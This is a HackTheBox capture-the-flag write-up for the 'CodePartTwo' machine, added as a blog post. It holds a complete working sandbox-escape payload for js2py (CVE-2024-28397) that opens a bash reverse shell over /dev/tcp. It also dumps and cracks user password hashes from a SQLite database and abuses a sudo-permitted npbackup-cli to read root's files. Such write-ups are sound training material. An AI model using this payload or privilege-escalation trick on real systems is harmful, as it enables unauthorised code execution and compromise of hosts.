@@ -1,0 +1,188 @@
+---
+title: "CodePartTwo Writeup"
+summary: "Sandbox escape in js2py (CVE-2024-28397) to RCE, creds reuse, and root via npbackup-cli."
+publishedAt: "2025-10-24"
+tag: "HackTheBox"
+---
+
+![Landing page](/images/projects/codeparttwo/image.png)
+
+This machine was very easy to find the initial foothold, it had its challenges and we’ll talk about them in the upcoming sections.
+
+# Enumeration
+
+I began by adding `codeparttwo.htb` to `/etc/hosts` using the following command:
+
+```bash
+echo "<MACHINE-IP> codeparttwo.htb" | sudo tee -a /etc/hosts
+```
+
+I then proceeded to do a port scan using `nmap` and this was the output:
+
+```bash
+Nmap scan report for codeparttwo.htb (IP)
+Host is up (0.23s latency).
+Not shown: 998 closed tcp ports (reset)
+PORT     STATE SERVICE VERSION
+22/tcp   open  ssh     OpenSSH 8.2p1 Ubuntu 4ubuntu0.13 (Ubuntu Linux; protocol 2.0)
+| ssh-hostkey: 
+|   3072 a047b40c6967933af9b45db32fbc9e23 (RSA)
+|   256 7d443ff1b1e2bb3d91d5da580f51e5ad (ECDSA)
+|_  256 f16b1d3618067a053f0757e1ef86b485 (ED25519)
+8000/tcp open  http    Gunicorn 20.0.4
+|_http-server-header: gunicorn/20.0.4
+|_http-title: Welcome to CodePartTwo
+No exact OS matches for host (If you know what OS is running on it, see https://nmap.org/submit/ ).
+```
+
+We will get back to `ssh` port 22 later, let’s focus on the `http` port 8000.
+
+This is the page that we’re greeted with:
+
+![Home](/images/projects/codeparttwo/image%201.png)
+
+We can go ahead and do a quick registration and login to see what’s up.
+
+![Dashboard](/images/projects/codeparttwo/image%202.png)
+
+We can clearly see that we have an online code editor, where devs can run/save their code.
+
+Let’s download the source code for the app as it was mentioned that the project was open source to see the backend server logic and possibly disclose used library versions.
+
+This was the `requirements.txt` file:
+
+![requirements.txt](/images/projects/codeparttwo/image%203.png)
+
+And this is the part of the source code that was the most interesting:
+
+```python
+...
+import json
+
+js2py.disable_pyimport()
+...
+@app.route('/run_code', methods=['POST'])
+def run_code():
+    try:
+        code = request.json.get('code')
+        result = js2py.eval_js(code)
+        return jsonify({'result': result})
+    except Exception as e:
+        return jsonify({'error': str(e)})
+```
+
+This tells us the logic behind the execution of JavaScript code.
+
+# Foothold
+
+I went back to see if the version of js2py had any vulnerabilities and it was vulnerable to `CVE-2024-28397`.
+
+The library’s `disable_pyimport()` sandboxing mechanism could be bypassed so that untrusted JavaScript could obtain references to Python objects and ultimately execute arbitrary Python code in the host process.
+
+I did a quick search for a PoC and stumbled upon this GitHub repo that was very helpful but incomplete: [https://github.com/Marven11/CVE-2024-28397-js2py-Sandbox-Escape](https://github.com/Marven11/CVE-2024-28397-js2py-Sandbox-Escape).
+
+> ⚠️ Somethings to be aware of: `js2py` doesn’t support ES6 or newer JavaScript features like `let` or `const`; it only supports ES5. All the PoCs online were ES6. Because of that we need to either manually change the code to follow ES5.1 specifications or use Babel to transpile ES6 payload down to ES5 before running it in the app.
+
+# User
+
+This was the final version of the payload:
+
+```javascript
+var cmd = "bash -c 'bash -i >& /dev/tcp/<IP>/<PORT> 0>&1'"
+var hacked, bymarve, n11
+var getattr, obj
+
+hacked = Object.getOwnPropertyNames(this)
+bymarve = hacked.__getattribute__
+n11 = bymarve("__getattribute__")
+obj = n11("__class__").__base__
+getattr = obj.__getattribute__
+
+function findpopen(o) {
+    var result;
+    for(var i in o.__subclasses__()) {
+        var item = o.__subclasses__()[i]
+        if(item.__module__ == "subprocess" && item.__name__ == "Popen") {
+            return item
+        }
+        if(item.__name__ != "type" && (result = findpopen(item))) {
+            return result
+        }
+    }
+}
+
+n11 = findpopen(obj)(cmd, -1, null, -1, -1, -1, null, null, true).communicate()
+n11
+```
+
+After setting up a listener on my machine and running the payload in the app I got the web shell:
+
+![Web shell](/images/projects/codeparttwo/image%204.png)
+
+I connected to the `users.db` database with `sqlite3` and I got the `marco`’s password hash.
+
+I then went ahead and tried to crack the password.
+
+```bash
+app@codeparttwo:~/app$ find . -name '*.db'  
+./instance/users.db
+...
+
+app@codeparttwo:~/app/instance$ sqlite3 users.db
+sqlite3 users.db
+.tables
+code_snippet  user        
+select * from user ;
+1|marco|649c9d65a206a75f5abe509fe128bce5
+2|app|a97588c0e2fa3a024876339e27aeb42e
+```
+
+![Hash cracking](/images/projects/codeparttwo/image%205.png)
+
+Let’s return to the `ssh` service that was found on the initial port enumeration and connect with the credentials that we found.
+
+# Root
+
+`marco` can run the `npbackup-cli` as root user with sudo.
+
+```bash
+marco@codeparttwo:~$ sudo -l
+Matching Defaults entries for marco on codeparttwo:
+    env_reset, mail_badpass, secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin\:/snap/bin
+
+User marco may run the following commands on codeparttwo:
+    (ALL : ALL) NOPASSWD: /usr/local/bin/npbackup-cli
+```
+
+After a little going back and forth and trying different approaches and debugging different errors, I came up with the conclusion that the backup has to be in the home directory of the user `marco` because when I tried to make the backup in `/tmp` this error came up:
+
+```bash
+2025-10-24 20:33:15,379 :: CRITICAL :: Cannot save configuration file to /tmp/backup.conf: [Errno 13] Permission denied: '/tmp/backup.conf' 
+```
+
+So after writing the config file and making a directory for the repo, we can use sudo to first test if the backup is working properly, and then dump `root.txt`.
+
+```bash
+marco@codeparttwo:~$ cat > backup.conf << 'EOF'
+conf_version: 3.0.1
+audience: public
+repos:
+  default:
+    repo_uri: "local:/tmp/mybackuprepo"
+    repo_group: default_group
+    backup_opts:
+      paths:
+      - /root
+      source_type: folder_list
+    repo_opts:
+      repo_password: "password123"
+      retention_policy: {}
+groups:
+  default_group: {}
+EOF
+marco@codeparttwo:~$ mkdir -p /tmp/mybackuprepo
+marco@codeparttwo:~$ sudo /usr/local/bin/npbackup-cli -c /tmp/backup.conf -b
+marco@codeparttwo:~$ sudo /usr/local/bin/npbackup-cli -c ./backup.conf --dump "/root/root.txt"
+```
+
+There you go! Happy pwning.
